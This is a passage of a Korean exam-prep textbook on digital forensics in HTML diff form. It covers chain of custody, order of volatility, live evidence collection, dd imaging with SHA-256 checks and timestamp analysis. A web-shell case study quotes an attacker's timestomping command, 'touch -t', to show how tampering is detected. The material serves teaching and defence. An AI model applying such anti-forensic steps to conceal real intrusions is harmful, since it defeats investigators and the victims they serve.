+<tr><th>무결성<br>(Integrity)</th><td>증거가 수집된 뒤 위·변조되지 않았음을 입증할 수 있어야 한다</td><td>수집 때 해시값을 계산하지 않아 나중에 같음을 증명할 수 없음</td></tr>
+</tbody>
+</table>
+</div>
+
+<p>5원칙은 국내 수험서가 정리한 묶음이다. 정당성·재현성·신속성의 영문은 통용되는 번역일 뿐 국제 표준의 용어가 아니며, 연계 보관성(Chain of Custody)과 무결성(Integrity)만 국제적으로 통용되는 용어다. 법정에서 디지털 증거가 증거 능력을 인정받으려면 사본이 원본과 같고 수집 뒤 바뀌지 않았음을 증명해야 하는데, 5원칙은 이 증명을 절차로 뒷받침하는 장치다.</p>
+
+<p>연계 보관성은 교재에 따라 "절차 연속성", "관리 연속성", "증거 보관의 연속성", "CoC"라고도 쓴다. Chain(사슬)이라는 말 그대로, 고리 하나가 빠지면 "그 사이에 누가 손댔을 수 있다"는 의심을 막을 수 없다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 260" role="img" aria-labelledby="f28t" xmlns="http://www.w3.org/2000/svg"><title id="f28t">연계 보관 기록의 사슬</title><defs><marker id="a28-28" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="30" width="120" height="56" rx="28" class="bx-plain"/><text x="70" y="54" class="t-c t-b">획득</text><text x="70" y="72" class="t-c t-s">현장 담당 A</text>
+<rect x="155" y="30" width="120" height="56" rx="28" class="bx-plain"/><text x="215" y="54" class="t-c t-b">포장·봉인</text><text x="215" y="72" class="t-c t-s">A, 입회인</text>
+<rect x="300" y="30" width="120" height="56" rx="28" class="bx-plain"/><text x="360" y="54" class="t-c t-b">이송</text><text x="360" y="72" class="t-c t-s">A → B 인계</text>
+<rect x="445" y="30" width="120" height="56" rx="28" class="bx-plain"/><text x="505" y="54" class="t-c t-b">분석</text><text x="505" y="72" class="t-c t-s">분석관 B</text>
+<rect x="590" y="30" width="120" height="56" rx="28" class="bx-plain"/><text x="650" y="54" class="t-c t-b">보관·제출</text><text x="650" y="72" class="t-c t-s">보관 담당 C</text>
+<path d="M130 58 H153" class="ln" marker-end="url(#a28-28)"/><path d="M275 58 H298" class="ln" marker-end="url(#a28-28)"/><path d="M420 58 H443" class="ln" marker-end="url(#a28-28)"/><path d="M565 58 H588" class="ln" marker-end="url(#a28-28)"/>
+<rect x="10" y="110" width="700" height="130" rx="6" class="bx-note"/>
+<text x="30" y="134" class="t-b">연계 보관 기록지 한 줄(인계 때마다 추가)</text>
+<text x="30" y="160" class="t-s">증거 번호 E-01 · 품목: 2.5인치 SSD, 제조사·모델·일련번호 · 수집: 2026-11-30 10:12, 서버실 R3, 수집자 A</text>
+<text x="30" y="182" class="t-s">SHA-256(원본) = 9f2c…e41a · 봉인 번호 S-0458 · 상태: 봉인 온전</text>
+<text x="30" y="204" class="t-s">인계: 11-30 14:05 A → B, 목적: 이미징·분석, 장소: 분석실 · 서명 A / B</text>
+<text x="30" y="226" class="t-s">반환: 12-02 09:30 B → C, 보관함 L-12 · 해시 재확인 일치 · 서명 B / C</text>
+</svg>
+<figcaption><b>그림 28-28</b> 연계 보관성. 증거가 손을 옮길 때마다 누가, 언제, 왜, 어떤 상태로 넘겼는지를 남긴다. 해시값은 기록지에 함께 적어 각 단계에서 다시 확인한다(해시값은 줄여 표시).</figcaption>
+</figure>
+
+<div class="trap"><strong>시험 함정</strong>
+<ul>
+<li>"연계 보관성"은 증거의 <strong>이동·보관 기록</strong>이고, "무결성"은 증거 <strong>내용이 바뀌지 않음</strong>이다. 둘을 바꿔 묻는 문제가 많다. 해시값 비교 = 무결성, 인수인계 서명 = 연계 보관성.</li>
+<li>"재현성"은 다른 사람이 같은 절차로 다시 했을 때 같은 결과가 나오는 것이다. 원본 대신 사본으로 분석해야 재현이 가능하다.</li>
+<li>회사 내부 조사라도 정당성은 필요하다. 사내 규정·동의·법령 근거 없이 개인정보를 뒤지면 증거로 쓸 수 없고, 그 자체가 위법이 될 수 있다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 12 -->
+<h2 id="s12">12. 포렌식 절차와 휘발성 순서</h2>
+
+<div class="motive"><strong>왜 순서가 있나</strong>
+현장에 도착했을 때 컴퓨터가 켜져 있다면 무엇부터 해야 할까. 하드디스크는 전원을 꺼도 내용이 남지만, 메모리의 프로세스 목록과 네트워크 연결, 디스크 암호화 키는 전원이 꺼지는 순간 사라진다. 그렇다고 메모리를 덤프하는 프로그램을 실행하면 그 프로그램이 메모리 일부를 덮어쓴다. 모든 것을 손대지 않고 얻을 수는 없으므로 "빨리 사라지는 것부터, 가장 적게 바꾸는 방법으로"라는 우선순위가 필요했다.
+</div>
+
+<figure class="fig">
+<svg viewBox="0 0 720 220" role="img" aria-labelledby="f29t" xmlns="http://www.w3.org/2000/svg"><title id="f29t">디지털 포렌식 수행 절차</title><defs><marker id="a28-29" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="30" width="125" height="66" rx="6" class="bx-key"/><text x="72" y="56" class="t-c t-b">사전 준비</text><text x="72" y="78" class="t-c t-s">영장·도구·인력</text>
+<rect x="152" y="30" width="125" height="66" rx="6" class="bx-plain"/><text x="214" y="56" class="t-c t-b">증거 수집</text><text x="214" y="78" class="t-c t-s">휘발성 → 비휘발성</text>
+<rect x="294" y="30" width="125" height="66" rx="6" class="bx-plain"/><text x="356" y="56" class="t-c t-b">포장·이송</text><text x="356" y="78" class="t-c t-s">봉인·정전기 방지</text>
+<rect x="436" y="30" width="125" height="66" rx="6" class="bx-proc"/><text x="498" y="56" class="t-c t-b">조사·분석</text><text x="498" y="78" class="t-c t-s">사본으로만 분석</text>
+<rect x="578" y="30" width="132" height="66" rx="6" class="bx-note"/><text x="644" y="56" class="t-c t-b">보고서 작성</text><text x="644" y="78" class="t-c t-s">사실·근거·한계</text>
+<path d="M135 63 H150" class="ln" marker-end="url(#a28-29)"/><path d="M277 63 H292" class="ln" marker-end="url(#a28-29)"/><path d="M419 63 H434" class="ln" marker-end="url(#a28-29)"/><path d="M561 63 H576" class="ln" marker-end="url(#a28-29)"/>
+<rect x="10" y="120" width="700" height="80" rx="6" class="bx"/>
+<text x="360" y="144" class="t-c t-s">모든 단계에 걸쳐: 연계 보관 기록 · 해시값 계산과 재확인 · 사진·동영상으로 현장 상태 기록 · 조치 시각 기록</text>
+<text x="360" y="168" class="t-c t-s">수집 현장에서는 화면에 보이는 내용, 연결된 케이블·장치, 전원 상태를 먼저 사진으로 남긴다</text>
+<text x="360" y="190" class="t-c t-s">교재에 따라 "증거물 획득 → 보관 및 이송 → 분석 및 조사 → 정밀 검토 → 보고서 작성"처럼 더 잘게 나눈다</text>
+</svg>
+<figcaption><b>그림 28-29</b> 디지털 포렌식 수행 절차. 분석은 원본이 아니라 검증된 사본(이미지)으로 한다.</figcaption>
+</figure>
+
+<h3>휘발성 순서</h3>
+
+<p><strong>휘발성 순서</strong>(Order of Volatility)는 증거가 사라지는 속도가 빠른 것부터 먼저 수집해야 한다는 원칙과 그 순서다. 인터넷 표준화 기구의 증거 수집 지침이 정리한 순서가 널리 쓰인다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 340" role="img" aria-labelledby="f30t" xmlns="http://www.w3.org/2000/svg"><title id="f30t">휘발성이 높은 것부터 낮은 것까지의 증거 순서</title><defs><marker id="a28-30" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="250" y="10" width="220" height="36" rx="4" class="bx-cipher"/><text x="360" y="33" class="t-c">① 레지스터, 캐시</text>
+<rect x="190" y="52" width="340" height="52" rx="4" class="bx-cipher"/><text x="360" y="74" class="t-c">② 라우팅 테이블, ARP 캐시, 프로세스 테이블,</text><text x="360" y="94" class="t-c">커널 통계, 메모리(RAM)</text>
+<rect x="160" y="110" width="400" height="36" rx="4" class="bx-key"/><text x="360" y="133" class="t-c">③ 임시 파일 시스템(/tmp, 스왑 등)</text>
+<rect x="130" y="152" width="460" height="36" rx="4" class="bx-key"/><text x="360" y="175" class="t-c">④ 디스크</text>
+<rect x="100" y="194" width="520" height="36" rx="4" class="bx-plain"/><text x="360" y="217" class="t-c">⑤ 원격 로그 서버, 모니터링 데이터</text>
+<rect x="70" y="236" width="580" height="36" rx="4" class="bx-plain"/><text x="360" y="259" class="t-c">⑥ 물리적 구성, 네트워크 토폴로지</text>
+<rect x="40" y="278" width="640" height="36" rx="4" class="bx-proc"/><text x="360" y="301" class="t-c">⑦ 보관 매체(백업 테이프, 아카이브)</text>
+<path d="M20 20 V320" class="ln" marker-end="url(#a28-30)"/>
+<text x="30" y="20" class="t-s">먼저</text><text x="30" y="334" class="t-s">나중</text>
+<text x="700" y="40" class="t-e t-sb">나노초~초</text><text x="700" y="330" class="t-e t-s">수년</text>
+</svg>
+<figcaption><b>그림 28-30</b> 휘발성 순서. 위로 갈수록 빨리 사라진다. 실무에서 레지스터·캐시는 따로 뜰 수 없으므로 사실상 메모리와 네트워크 상태가 첫 번째 수집 대상이다.</figcaption>
+</figure>
+
+<h3>활성 시스템에서의 휘발성 정보 수집</h3>
+
+<p>전원이 켜진 시스템에서 증거를 수집하는 것을 <strong>라이브 포렌식</strong>(Live Forensics) 또는 활성 시스템 분석이라 하고, 전원을 끈 뒤 저장 매체만 분석하는 것을 <strong>사후 분석</strong>(Post-mortem Analysis, Dead Analysis)이라 한다. 라이브 수집은 다음 원칙을 따른다.</p>
+
+<ul>
+<li>감염된 시스템의 명령어를 쓰지 않는다. 루트킷이 <code>ps</code>, <code>netstat</code>을 바꿔 놓았을 수 있다. 읽기 전용 매체에 담아 간 <strong>정적 컴파일된 신뢰 바이너리</strong>를 실행한다.</li>
+<li>결과는 시스템 디스크가 아니라 <strong>외부 저장장치나 네트워크</strong>로 내보낸다. 디스크에 쓰면 미할당 영역(Unallocated Space)의 삭제된 증거를 덮어쓴다.</li>
+<li>실행한 명령과 시각을 모두 기록한다. 수집 행위가 남긴 흔적과 공격자의 흔적을 나중에 구별하기 위해서다.</li>
+</ul>
+
+<pre><code># 신뢰 바이너리(/mnt/ir/bin)로 수집, 결과는 외부 USB(/mnt/usb/case01)에 저장
+/mnt/ir/bin/date                  &gt; /mnt/usb/case01/00_date.txt
+/mnt/ir/bin/ss -antup             &gt; /mnt/usb/case01/01_sockets.txt
+/mnt/ir/bin/ps auxww              &gt; /mnt/usb/case01/02_ps.txt
+/mnt/ir/bin/lsof -nP              &gt; /mnt/usb/case01/03_lsof.txt
+/mnt/ir/bin/ip neigh              &gt; /mnt/usb/case01/04_arp.txt
+/mnt/ir/bin/ip route              &gt; /mnt/usb/case01/05_route.txt
+{ /mnt/ir/bin/w; /mnt/ir/bin/last; } &gt; /mnt/usb/case01/06_users.txt
+/mnt/ir/bin/sha256sum /mnt/usb/case01/*.txt &gt; /mnt/usb/case01/hashes.txt</code></pre>
+
+<ul>
+<li>1행: 수집 시작 시각. 시스템 시계가 실제 시각과 얼마나 어긋났는지도 함께 적는다.</li>
+<li>2행: TCP(Transmission Control Protocol)·UDP(User Datagram Protocol)의 모든 소켓(<code>-a</code>), 숫자 그대로(<code>-n</code>), 해당 프로세스(<code>-p</code>). 공격자 C2(Command and Control, 명령·제어) 서버 연결과 백도어 리스닝 포트가 여기서 보인다.</li>
+<li>3~4행: 프로세스 목록과 열린 파일. 디스크에서 지워졌지만 아직 실행 중인 악성 파일은 <code>lsof</code>에 <code>(deleted)</code>로 나타나며, 실행 중인 동안은 <code>/proc/PID/exe</code>로 복사해 낼 수 있다.</li>
+<li>5~6행: ARP(Address Resolution Protocol) 캐시(ARP Cache)와 라우팅 테이블(Routing Table). 내부 다른 호스트와의 통신 흔적, 조작된 경로를 확인한다.</li>
+<li>7행: 현재 로그인 사용자와 로그인 이력(SECTION 17의 utmp·wtmp). 중괄호로 묶어 두 명령의 출력을 한 파일로 보낸다.</li>
+<li>8행: 수집 결과 파일의 해시를 바로 계산해 무결성 근거를 남긴다.</li>
+</ul>
+
+<p>윈도우에서는 같은 목적으로 <code>netstat -ano</code>(연결과 PID), <code>tasklist /v</code>(프로세스), <code>ipconfig /all</code>, <code>arp -a</code>, <code>net session</code>(이 서버에 붙은 원격 세션), <code>doskey /history</code>(현재 콘솔의 명령 이력)를 신뢰 매체에서 실행한다. 메모리 전체는 전용 수집 도구로 덤프하고, 메모리 분석 도구(예: Volatility)로 프로세스 목록, 네트워크 연결, 주입된 코드 영역을 찾는다. 메모리 분석은 숨긴 프로세스(루트킷이 목록에서 빼 둔 것)와 파일 없이 메모리에만 상주하는 악성코드를 찾는 거의 유일한 방법이다.</p>
+
+<div class="deep"><strong>심화 — 전원을 어떻게 끌 것인가</strong>
+<p>휘발성 정보를 수집한 뒤 디스크를 확보하려면 전원을 꺼야 한다. 정상 종료(shutdown)는 파일 시스템을 깨끗하게 닫지만, 종료 과정에서 임시 파일이 지워지고 로그가 기록되며, 공격자가 심어 둔 종료 스크립트가 증거를 지울 수도 있다. 전원 코드를 바로 뽑으면 디스크 상태가 그 순간에 얼어붙지만 파일 시스템이 불완전하게 남고, 데이터베이스는 손상될 수 있다. 정답은 하나가 아니며 시스템의 성격으로 정한다. 특히 <strong>전체 디스크 암호화</strong>(FDE, Full Disk Encryption)가 걸린 시스템은 전원이 꺼지는 순간 디스크가 다시 잠기고 키는 메모리에서 사라진다. 켜져 있는 동안 메모리를 덤프하거나, 잠금이 풀린 상태의 논리 볼륨을 이미징해야 한다. "켜져 있으면 켜 둔 채, 꺼져 있으면 꺼 둔 채로 일단 판단한다"는 현장 원칙이 여기서 나온다.</p>
+</div>
+
+<div class="trap"><strong>시험 함정</strong>
+<ul>
+<li>휘발성 순서에서 <strong>메모리가 디스크보다 먼저</strong>, 디스크가 원격 로그·백업보다 먼저다. "하드디스크 이미징을 먼저 하고 메모리를 수집한다"는 틀리다.</li>
+<li>라이브 수집 결과를 피해 시스템의 디스크에 저장하면 증거를 덮어쓴다. 외부 매체로.</li>
+<li>라이브 포렌식은 수집 행위 자체가 시스템을 바꾼다(메모리 일부 덮어쓰기). 그래서 "어떤 명령을 언제 실행했는지" 기록이 재현성과 정당성의 근거가 된다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 13 -->
+<h2 id="s13">13. 증거 획득과 무결성 입증</h2>
+
+<div class="motive"><strong>왜 이미지를 뜨나</strong>
+원본 디스크를 그냥 컴퓨터에 연결해 열어 보면 운영체제가 자동으로 마운트하면서 접근 시각과 저널을 바꾸고, 휴지통이나 썸네일 캐시 파일을 새로 만든다. 그 순간 원본이 변하고 무결성을 주장할 수 없다. 또 분석 중 실수로 파일을 지우면 되돌릴 수 없다. 그래서 원본은 쓰기를 막은 채 비트 단위로 한 번만 복제하고(이미징), 복제본이 원본과 같다는 것을 해시로 증명한 뒤, 모든 분석은 복제본으로 한다.
+</div>
+
+<ul>
+<li><strong>쓰기 방지 장치</strong>(Write Blocker): 저장 매체와 분석 컴퓨터 사이에 연결해 읽기 명령만 통과시키고 쓰기 명령은 막는 장치나 소프트웨어다. 하드웨어 방식이 신뢰도가 높다.</li>
+<li><strong>디스크 이미징</strong>(Disk Imaging): 파일 단위 복사가 아니라 매체의 처음 섹터부터 마지막 섹터까지 비트 단위로 그대로 복제하는 것이다. 미할당 영역과 슬랙 공간(Slack Space), 삭제된 파일의 잔재까지 함께 복제된다. 원시(raw, dd) 형식과 메타데이터·해시·압축을 함께 담는 포렌식 전용 형식(예: E01)이 있다.</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 280" role="img" aria-labelledby="f31t" xmlns="http://www.w3.org/2000/svg"><title id="f31t">쓰기 방지 장치를 거친 이미징과 해시 비교</title><defs><marker id="a28-31" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="b28-31" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="40" width="130" height="60" rx="6" class="bx-key"/><text x="75" y="66" class="t-c t-b">원본 디스크</text><text x="75" y="86" class="t-c t-s">/dev/sdb</text>
+<rect x="190" y="40" width="130" height="60" rx="6" class="bx-proc"/><text x="255" y="66" class="t-c t-b">쓰기 방지</text><text x="255" y="86" class="t-c t-s">읽기만 통과</text>
+<rect x="370" y="40" width="140" height="60" rx="6" class="bx"/><text x="440" y="66" class="t-c t-b">분석용 PC</text><text x="440" y="86" class="t-c t-s">이미징 도구</text>
+<rect x="560" y="40" width="150" height="60" rx="6" class="bx-plain"/><text x="635" y="66" class="t-c t-b">이미지 파일</text><text x="635" y="86" class="t-c t-s">case01.dd</text>
+<path d="M140 62 H188" class="ln" marker-end="url(#a28-31)"/><path d="M320 62 H368" class="ln" marker-end="url(#a28-31)"/><path d="M510 70 H558" class="ln" marker-end="url(#a28-31)"/>
+<path d="M368 84 H322" class="ln-bad" marker-end="url(#b28-31)"/><text x="345" y="118" class="t-c t-sb">쓰기 명령 차단</text>
+<rect x="10" y="150" width="300" height="50" rx="6" class="bx-key"/><text x="160" y="172" class="t-c t-s">SHA-256(원본)</text><text x="160" y="190" class="t-c t-m t-s">3b1f…a07c</text>
+<rect x="410" y="150" width="300" height="50" rx="6" class="bx-plain"/><text x="560" y="172" class="t-c t-s">SHA-256(이미지)</text><text x="560" y="190" class="t-c t-m t-s">3b1f…a07c</text>
+<rect x="320" y="155" width="80" height="40" rx="20" class="bx-proc"/><text x="360" y="180" class="t-c t-b">일치</text>
+<path d="M75 100 V148" class="ln-dash"/><path d="M635 100 V148" class="ln-dash"/>
+<text x="360" y="232" class="t-c t-s">일치하면 이미지 = 원본임을 입증. 분석 전·후에도 이미지 해시를 다시 계산해 분석 중 변경이 없었음을 보인다.</text>
+<text x="360" y="256" class="t-c t-s">원본은 봉인 보관, 분석은 이미지의 사본(작업 사본)으로</text>
+</svg>
+<figcaption><b>그림 28-31</b> 이미징과 무결성 확인. 원본 해시와 이미지 해시가 같으면, 이미지로 얻은 분석 결과를 원본에 대한 것으로 주장할 수 있다(해시값은 줄여 표시).</figcaption>
+</figure>
+
+<pre><code># 원본(/dev/sdb)은 하드웨어 쓰기 방지 장치 뒤에 연결되어 있다
+sha256sum /dev/sdb | tee /mnt/evid/case01/source.sha256
+dd if=/dev/sdb of=/mnt/evid/case01/case01.dd bs=4M conv=noerror,sync status=progress
+sha256sum /mnt/evid/case01/case01.dd | tee /mnt/evid/case01/image.sha256</code></pre>
+
+<ul>
+<li>1행: 원본 장치 전체의 해시. <code>tee</code>로 화면과 파일에 함께 남긴다.</li>
+<li>2행: <code>if</code> 입력, <code>of</code> 출력, <code>bs=4M</code> 한 번에 읽는 크기. <code>conv=noerror</code>는 읽기 오류가 나도 멈추지 않고, <code>sync</code>는 못 읽은 블록을 0으로 채워 이후 데이터의 위치(오프셋)가 밀리지 않게 한다. 오류가 있었다면 그 사실과 위치를 기록해야 하며, 그 경우 원본 해시와 이미지 해시가 달라질 수 있다. 또 <code>bs=4M</code>이면 오류 한 번에 4MiB 블록 전체가 0으로 채워져 읽을 수 있던 섹터까지 잃는다. 오류가 예상되면 블록 크기를 섹터 크기로 줄이거나 ddrescue·dc3dd 같은 도구를 쓴다.</li>
+<li>3행: 이미지의 해시. 1행 값과 같아야 한다. 이미징과 동시에 해시를 계산하고 오류를 기록해 주는 포렌식용 도구(dc3dd, 전용 이미저)를 쓰기도 한다.</li>
+</ul>
+
+<h3>계산 예: 디스크 이미지에서 파티션 열기</h3>
+
+<pre><code>$ mmls case01.dd
+DOS Partition Table
+Offset Sector: 0
+Units are in 512-byte sectors
+
+      Slot      Start        End          Length       Description
+000:  Meta      0000000000   0000000000   0000000001   Primary Table (#0)
+001:  -------   0000000000   0000002047   0000002048   Unallocated
+002:  000:000   0000002048   0041945087   0041943040   Linux (0x83)
+
+$ mount -o ro,noload,noexec,loop,offset=1048576 case01.dd /mnt/case01</code></pre>
+
+<ul>
+<li><code>mmls</code>(포렌식 도구 모음 The Sleuth Kit의 명령)는 이미지 안의 파티션 배치를 보여 준다. 단위는 512바이트 섹터다.</li>
+<li>리눅스 파티션은 2048번 섹터에서 시작한다. 바이트 오프셋은 2048 × 512 = <strong>1,048,576</strong>이다. 길이 41,943,040섹터 × 512 = 21,474,836,480바이트 = 20GiB.</li>
+<li><code>ro</code> 읽기 전용, <code>noload</code> ext3/ext4 저널 재생을 하지 않음(재생하면 이미지 내용이 바뀐다), <code>noexec</code> 이미지 안의 프로그램 실행 금지, <code>loop,offset=</code> 파일의 해당 위치를 장치처럼 연결.</li>
+</ul>
+
+<div class="deep"><strong>심화 — 왜 SHA-256인가, MD5(Message-Digest Algorithm 5)는 이제 안 되는가</strong>
+<p>포렌식에서 해시가 막아야 하는 것은 "누군가 이미지를 고친 뒤 같은 해시가 나오게 만드는 것", 즉 이미 정해진 원본 해시에 맞추는 <strong>제2 역상</strong>(Second Preimage) 공격이다. MD5(Message-Digest Algorithm 5)와 SHA-1(Secure Hash Algorithm 1)에서 실용적으로 깨진 것은 공격자가 두 입력을 함께 골라 같은 해시를 만드는 <strong>충돌</strong>(Collision)이고, 고정된 해시값에 맞추는 제2 역상은 아직 실용적이지 않다(SECTION 05). 그래서 과거 MD5로 기록한 증거가 곧바로 무효가 되지는 않는다. 그러나 충돌이 가능하다는 것은 "증거를 만드는 쪽이 처음부터 두 가지 버전을 준비했을" 가능성을 남기므로, 지금은 SHA-2(Secure Hash Algorithm 2) 계열의 SHA-256 같은 충돌 저항성(Collision Resistance)이 남아 있는 해시를 쓰고, 도구에 따라 두 종류의 해시를 함께 기록한다.</p>
+</div>
+
+<div class="deep"><strong>심화 — SSD와 쓰기 방지의 한계</strong>
+<p>SSD는 운영체제가 지운 블록을 알려 주는 TRIM 명령을 받은 뒤 컨트롤러가 내부 정리(가비지 컬렉션)로 해당 블록을 실제로 비운다. 이 작업은 전원만 들어오면 호스트의 쓰기 명령 없이 진행될 수 있어서, 쓰기 방지 장치를 달아도 삭제된 데이터가 사라지거나 두 번의 해시 계산 결과가 달라지는 일이 생길 수 있다. 하드디스크에서는 쉽던 삭제 파일 복구가 SSD에서는 어려운 이유이기도 하다. 이런 경우 차이가 생긴 사실과 원인을 보고서에 적고, 이미징 직후의 이미지 해시를 기준으로 삼는다.</p>
+</div>
+
+<div class="trap"><strong>시험 함정</strong>
+<ul>
+<li>포렌식 이미지는 <strong>비트 단위(섹터 단위) 복제</strong>다. 파일 복사(복사·붙여넣기)로는 삭제된 파일, 슬랙, 미할당 영역을 얻을 수 없다.</li>
+<li>해시값 비교로 입증하는 것은 <strong>무결성</strong>이다. 해시는 증거를 숨기는(기밀성) 수단이 아니다.</li>
+<li>분석은 원본이 아니라 <strong>사본</strong>으로 한다. 원본은 봉인 보관하고 필요하면 다시 이미지를 뜬다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 14 -->
+<h2 id="s14">14. 증거 분석 기법</h2>
+
+<div class="motive"><strong>왜 이런 기법이 필요한가</strong>
+공격자는 흔적을 지우려 한다. 파일을 삭제하고, 로그를 비우고, 악성 파일의 날짜를 오래된 것으로 바꾼다. 그런데 운영체제는 파일을 지울 때 내용까지 지우지 않고 "이 자리는 비었다"고 표시만 하고, 시각 정보도 한 곳이 아니라 여러 곳에 남긴다. 분석 기법은 이 틈을 이용한다. 여러 출처의 시각을 한 줄로 세우고(타임라인), 표시만 지워진 자리를 뒤지고(카빙·슬랙), 운영체제가 사용자 몰래 남긴 기록(아티팩트[Artifact])을 읽는다.
+</div>
+
+<h3>타임라인 분석과 MAC 시각</h3>
+
+<p>파일 시스템은 파일마다 여러 개의 시각을 기록한다. 흔히 <strong>MAC 시각</strong>(MAC Time)이라고 부른다. 리눅스(ext 계열)와 윈도우(NTFS[New Technology File System])에서 C의 뜻이 다르다는 점이 중요하다.</p>
+
+<table>
+<thead><tr><th>기호</th><th>리눅스 ext4</th><th>윈도우 NTFS</th></tr></thead>
+<tbody>
+<tr><th>M</th><td>mtime: 파일 <strong>내용</strong> 수정 시각</td><td>내용 수정 시각</td></tr>
+<tr><th>A</th><td>atime: 마지막 접근 시각(설정에 따라 갱신이 제한됨)</td><td>마지막 접근 시각(설정에 따라 갱신이 꺼져 있을 수 있음)</td></tr>
+<tr><th>C</th><td>ctime: inode(<strong>메타데이터</strong>) 변경 시각. 권한·소유자·이름 변경, 내용 변경 때 갱신. <strong>생성 시각이 아니다</strong></td><td>MFT(Master File Table) 레코드 변경 시각(교재에 따라 C를 생성 시각으로 쓰기도 한다)</td></tr>
+<tr><th>B</th><td>crtime(Birth): 생성 시각. ext4에 있으며 최신 <code>stat</code>이 보여 준다</td><td>생성 시각</td></tr>
+</tbody>
+</table>
+
+<pre><code>$ stat /var/www/html/data/img/thumb_0412.php
+  File: /var/www/html/data/img/thumb_0412.php
+  Size: 412         Blocks: 8          IO Block: 4096   regular file
+Access: 2026-11-30 03:24:30.118 +0900
+Modify: 2024-03-15 10:00:00.000 +0900
+Change: 2026-11-30 03:22:16.904 +0900
+ Birth: 2026-11-30 03:20:41.552 +0900</code></pre>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" aria-labelledby="f32t" xmlns="http://www.w3.org/2000/svg"><title id="f32t">타임스탬프 조작의 흔적을 읽는 법</title><defs><marker id="a28-32" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<path d="M30 150 H700" class="ln" marker-end="url(#a28-32)"/>
+<rect x="40" y="120" width="120" height="60" rx="6" class="bx-cipher"/><text x="100" y="144" class="t-c t-b">Modify</text><text x="100" y="164" class="t-c t-s">2024-03-15 10:00</text>
+<text x="200" y="146" class="t-c t-s">… 약 2년 8개월 …</text>
+<rect x="260" y="40" width="130" height="56" rx="6" class="bx-plain"/><text x="325" y="62" class="t-c t-b">Birth 03:20:41</text><text x="325" y="82" class="t-c t-s">업로드 POST와 같은 초</text>
+<rect x="400" y="190" width="140" height="56" rx="6" class="bx-key"/><text x="470" y="212" class="t-c t-b">Change 03:22:16</text><text x="470" y="232" class="t-c t-s">touch로 시각 변경</text>
+<rect x="560" y="40" width="140" height="56" rx="6" class="bx-plain"/><text x="630" y="62" class="t-c t-b">Access 03:24:30</text><text x="630" y="82" class="t-c t-s">wget 실행 요청</text>
+<path d="M325 96 V148" class="ln-thin"/><path d="M470 152 V188" class="ln-thin"/><path d="M630 96 V148" class="ln-thin"/>
+<text x="360" y="280" class="t-c t-s">생성(Birth)보다 수정(Modify)이 2년 이상 앞선다 → 수정 시각을 일부러 과거로 바꾼 정황(타임스톰핑)</text>
+</svg>
+<figcaption><b>그림 28-32</b> stat 결과를 시간축에 놓은 것(축 비례 아님). 공격자는 <code>touch -t</code>로 mtime·atime을 과거로 바꿀 수 있지만, 그 순간 ctime이 현재 시각으로 갱신되는 것은 일반 사용자 도구로 막을 수 없다.</figcaption>
+</figure>
+
+<ul>
+<li>Birth(03:20:41)가 웹 로그의 업로드 POST(03:20:41)와 일치한다. 이 파일이 업로드로 생겼다는 강한 근거다.</li>
+<li>Modify가 Birth보다 2년 이상 앞선다. 압축 해제나 <code>cp -p</code>처럼 원래 시각을 보존하는 복사에서도 생기는 모양이므로 이것만으로 조작이라고 단정하지 않는다. 그러나 업로드로 막 만들어진 파일이므로 원래 시각을 보존할 이유가 없다. 다른 정황(Change 시각, 명령 이력)과 함께 보면 <code>touch -t 202403151000</code> 같은 조작으로 판단할 수 있다. 이처럼 파일의 시각 정보를 일부러 바꿔 조사를 속이는 행위를 <strong>타임스톰핑</strong>(Timestomping, timestamp + stomp: 시각을 짓밟아 뭉갠다)이라 한다.</li>
+<li>Change(03:22:16)는 바로 그 시각 변경 작업이 일어난 때를 가리킨다. 10절 접근 로그 4행의 <code>touch</code> 요청과 같은 초다.</li>
+<li>Access(03:24:30)는 웹 로그의 마지막 웹셸 실행 시각과 같다. 웹 서버가 파일을 읽어 실행했기 때문이다.</li>
+</ul>
+
+<p>타임라인 분석(Timeline Analysis)은 파일 시스템 시각, 로그, 레지스트리(Registry), 브라우저 기록 같은 여러 출처의 시각을 한 줄로 합쳐 사건의 순서를 재구성하는 기법이다. SECTION 17에서 본 로그 상관 분석이 그 일부다. 모든 출처가 같은 시간대(UTC 또는 현지 시각)로 정규화되어야 하고, 시스템 시계가 실제와 얼마나 어긋났는지 보정해야 한다.</p>
+
+<div class="deep"><strong>심화 — NTFS의 두 벌 시각</strong>
+<p>NTFS는 파일마다 MFT 레코드 안의 두 속성에 시각을 따로 저장한다. 표준 정보 속성($STANDARD_INFORMATION)의 MACB는 탐색기가 보여 주는 값이고, 일반 API로 쉽게 바꿀 수 있다. 파일 이름 속성($FILE_NAME)에도 MACB가 있는데, 이 값은 주로 파일이 생성·이동·이름 변경될 때 커널이 기록하며 일반 API로는 직접 고치기 어렵다. 타임스톰핑 도구가 앞의 값만 과거로 바꾸면 "파일 이름 속성의 생성 시각이 표준 정보 속성의 생성 시각보다 늦은" 모순이 생기고, 이것이 조작을 찾는 대표적 단서다. 다만 정교한 도구는 파일을 옮기는 요령으로 두 값을 함께 바꾸기도 하므로, 시각만 믿지 말고 로그와 저널($UsnJrnl, $LogFile) 같은 다른 출처와 교차 확인한다.</p>
+</div>
+
+<h3>삭제 파일과 슬랙 공간</h3>
+
